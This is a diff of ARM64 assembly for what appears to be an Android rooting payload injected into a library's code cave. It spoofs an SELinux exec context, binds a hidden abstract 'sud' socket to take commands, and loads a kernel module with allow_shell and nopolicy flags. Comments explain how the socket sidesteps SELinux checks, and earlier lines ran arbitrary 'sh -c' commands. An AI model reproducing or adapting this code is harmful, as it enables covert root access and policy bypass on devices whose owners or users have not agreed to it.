@@ -13,8 +13,6 @@ libcxx_data:
 
 mutex_file:
     .asciz "/dev/df"
-mk_fh:
-    .asciz "/dev/dfH"
 exe_path:
     .asciz "/vendor/bin/insmod"
 selinux_ctx:
@@ -22,40 +20,35 @@ selinux_ctx:
 selinux_ctx_end:
 attr_exec:
     .asciz "/proc/self/attr/exec"
-err_file:
-    .asciz "/data/local/tmp/inserr"
 mk_r0:
     .asciz "/dev/dfr0"
 mk_r1:
     .asciz "/dev/dfr1"
 mk_m0:
     .asciz "/dev/dfm0"
-sudsock_path:
-    .asciz "/dev/.sud"
-sh_path:
-    .asciz "/system/bin/sh"
-mk_probe:
-    .asciz "/dev/dfPROBE"
-mk_ws:
-    .asciz "/dev/dfws"
 mk_rooted:
     .asciz "/dev/dfROOTED"
+sh_path:
+    .asciz "/system/bin/sh"
+mk_ws:
+    .asciz "/dev/dfws"
 dash_c:
     .asciz "-c"
+p_nokprobe:
+    .asciz "nokprobe=1"
+p_allow_shell:
+    .asciz "allow_shell=1"
+p_nopolicy:
+    .asciz "nopolicy=1"
 ko_target:
     .ascii "/vendor/lib64/libbinderdebug.so\0"
 ko_target_end:
-    .skip 32, 0                             /* pad to 64 bytes — longest candidate path */
+    .skip 9, 0                              /* capacity 40B: fits 39-char flacdec path + NUL */
 
     .balign 4
     .global libcxx_ko_target_off
 libcxx_ko_target_off:
     .int ko_target - libcxx_data
-    .global libcxx_soft_reboot_off
-libcxx_soft_reboot_off:
-    .int soft_reboot_flag - libcxx_data
-soft_reboot_flag:
-    .byte 0
 
     .align 4
 
@@ -99,14 +92,6 @@ libcxx_start:
 
     // return if fail to open (file exist)
     tbnz    w0, #31, return
-    // hook-fire proof (fresh mtime every firing, plain CREAT): separates
-    // "hook never fired" from "worker died". Worker never touches dfH.
-    mov     x0, -100
-    adr     x1, mk_fh
-    movl    x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
-    mov     x3, #0420
-    mov     x8, #SYS_openat
-    svc     0
 
     sub     sp, sp, 16
 
@@ -203,22 +188,31 @@ g_mkrc:
     blt     worker_cleanup
     mov     x19, x0               // srv fd
     mov     w9, #1
-    strh    w9, [sp, 64]
-    adr     x9, sudsock_path
-    add     x10, sp, #66
-    mov     x11, xzr
-sv_path:
-    ldrb    w12, [x9, x11]
-    strb    w12, [x10, x11]
-    add     x11, x11, #1
-    cbnz    w12, sv_path
+    strh    w9, [sp, 64]          // sun_family = AF_UNIX
+    // run-27: ABSTRACT-namespace sud socket. No filesystem node is
+    // created -> unix_mknod()/the SELinux mknod check never runs ->
+    // bind succeeds while enforcing. Layout: [66]=0 abstract flag,
+    // [67..69]="sud", [70]=trailing NUL (Android cutils convention).
+    strb    wzr, [sp, 66]
+    mov     w9, #0x7573           // "su" little-endian (0x73,0x75)
+    strh    w9, [sp, 67]
+    mov     w9, #0x64             // "d"
+    strb    w9, [sp, 69]
+    strb    wzr, [sp, 70]
+    // (run-32: old run-26 µs-sequenced selinuxfs enforce write removed —
+    // dead weight: binds fail via abstract route now; bytes needed for the
+    // shell exec-context fix below).
     mov     x0, x19
     add     x1, sp, #64
-    mov     x2, #110
+    mov     x2, #6                // abstract name len: 2 family + 1 flag + 3 chars
+                                  // NO trailing NUL: cutils/Java convention (AOSP
+                                  // socket_local_client_connect uses offsetof+1+strlen);
+                                  // kernel abstract match is length-exact (run-29 fix:
+                                  // len 7 made "@sud@" -> connect ECONNREFUSED).
     mov     x8, #SYS_bind
     svc     0
     cmp     w0, #0
-    blt     worker_cleanup
+    blt     g_binde
     mov     x0, x19
     mov     x1, #4
     mov     x8, #SYS_listen
@@ -240,15 +234,6 @@ sv_accept:
     cmp     w0, #0
     blt     sv_accept
     str     x0, [sp, 24]        // client fd
-    // v82: dfPROBE marker (accepted a client — connect alone proves
-    // nothing, listen backlog completes it; only accept proves alive).
-    // Marker fds intentionally leaked (few accepts/boot, one-shot worker).
-    mov     x0, -100
-    adr     x1, mk_probe
-    movl    x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
-    mov     x3, #0420
-    mov     x8, #SYS_openat
-    svc     0
     // Read command (<=96B) into [sp, 80] (frame 192: 80+96=176 fits).
     // shutdownOutput) = zero-fork probe: worker itself creates dfROOTED
     // (NO fork/exec). Non-empty = ladder: fork + exec sh -c <buf>.
@@ -262,12 +247,17 @@ sv_accept:
     add     x9, sp, #80
     strb    wzr, [x9, w0, sxtw]  // NUL-terminate at count
 sv_fork:
-    // vfork per client (CLONE_VM: no page-table copy, no reclaim spike;
-    // CLONE_VFORK: parent blocks till child execs/exits, no orphan).
-    mov     x0, #(SIGCHLD|0x100|0x4000)
+    // run-31: PLAIN fork per client (SIGCHLD only). The vfork variant
+    // (CLONE_VM|CLONE_VFORK) DEADLOCKED on GXDH: the child was found
+    // sleeping in execve forever (rink-observed 2026-10-18: pid sat in
+    // S with init argv, never exec'd), which suspended the worker and
+    // queued every later command unaccepted. The grandchild insmod
+    // path already uses plain clone and works; match it.
+    mov     x0, #SIGCHLD
     mov     x1, xzr
     mov     x2, xzr
     mov     x3, xzr
+    mov     x4, xzr
     mov     x8, #SYS_clone
     svc     0
     cbz     w0, sv_child
@@ -299,7 +289,10 @@ sv_wstat:
     svc     0
     b       sv_accept
 sv_zero:
-    // zero-fork probe: fixed target (generality is v83's problem).
+    // zero-fork probe: connection with no command data (probe connects,
+    // shutdowns output, sends nothing) -> create /dev/dfROOTED so the
+    // app can confirm the full round-trip (restored run-29; cave had
+    // slack for it after the abstract-len fix).
     mov     x0, -100
     adr     x1, mk_rooted
     movl    x2, (O_WRONLY|O_CREAT|O_CLOEXEC)
@@ -312,18 +305,43 @@ sv_close:
     svc     0
     b       sv_accept
 sv_child:
-    // ladder: argv [sh, "-c", buf, NULL] ([sp, 0..24]; cfd slot reused,
-    // child never returns). sh -c never reads stdin: socket only carries
-    // the command. exec fail -> exit 127 (dfws tells it apart).
-    adr     x0, sh_path
+    // run-40: 'K' -> kv_child: insmod the KKO carrier with the upstream
+    // flag set (nokprobe=1 first: the no-params load crashed the device
+    // 2026-10-18 02:38, silent reset — kprobes are the prime suspect).
+    // Anything else: exit 127 (the old auto-transition shell route is
+    // powerless on this ROM; dfws still records the failure).
+    ldrb    w9, [sp, #80]
+    cmp     w9, #0x4B           // 'K'
+    b.eq    kv_child
+    mov     x0, #127
+    mov     x8, #94
+    svc     0
+kv_child:
+    // attr/exec = vendor_modprobe (same as grandchild), then
+    // /vendor/bin/insmod <ko_target> nokprobe=1 allow_shell=1
+    // nopolicy=1
+    mov     x0, -100
+    adr     x1, attr_exec
+    movl    x2, (O_WRONLY|O_CLOEXEC)
+    mov     x8, #SYS_openat
+    svc     0
+    adr     x1, selinux_ctx
+    mov     x2, selinux_ctx_end - selinux_ctx
+    mov     x8, #SYS_write
+    svc     0
+    adr     x0, exe_path
     str     x0, [sp, 0]
-    adr     x0, dash_c
+    adr     x0, ko_target
     str     x0, [sp, 8]
-    add     x0, sp, #80
+    adr     x0, p_nokprobe
     str     x0, [sp, 16]
-    str     xzr, [sp, 24]
+    adr     x0, p_allow_shell
+    str     x0, [sp, 24]
+    adr     x0, p_nopolicy
+    str     x0, [sp, 32]
+    str     xzr, [sp, 40]
     mov     x1, sp
-    adr     x0, sh_path
+    adr     x0, exe_path
     mov     x2, xzr
     mov     x8, #SYS_execve
     svc     0
@@ -351,22 +369,16 @@ grandchild:
     mov     x2, selinux_ctx_end - selinux_ctx
     mov     x8, #SYS_write
     svc     0
+    // NOTE: close(1)/close(2) was tried here and REVERTED (2026-10-17):
+    // explicit console-fd close/flush may itself hit the dead PL011 UART
+    // and stall the CPU (run 12 died ~1-2s after mutex with the closes in
+    // place; runs 5-8 without them survived). Failure-path console output
+    // is instead avoided by loading only always-success modules.
     adr     x1, exe_path
     str     x1, [sp]
     adr     x1, ko_target
     str     x1, [sp, 8]
     str     xzr, [sp, 16]
-    mov     x0, -100
-    adr     x1, err_file
-    movl    x2, (O_WRONLY|O_CREAT|O_APPEND|O_CLOEXEC)
-    mov     x3, #0644
-    mov     x8, #SYS_openat
-    svc     0
-    mov     x1, x0
-    mov     x0, #2
-    mov     x2, xzr
-    mov     x8, #SYS_dup3
-    svc     0
     adr     x0, exe_path
     mov     x1, sp
     mov     x2, xzr
@@ -375,6 +387,10 @@ grandchild:
     mov     x0, #1
     mov     x8, #SYS_exit
     svc     0
+g_binde:
+    // bind failed: straight to cleanup (run-34: dfE marker dropped for
+    // space; the abstract bind is proven to work).
+    b       worker_cleanup
 myexit:
     mov     x0, #1
     mov     x8, #SYS_exit
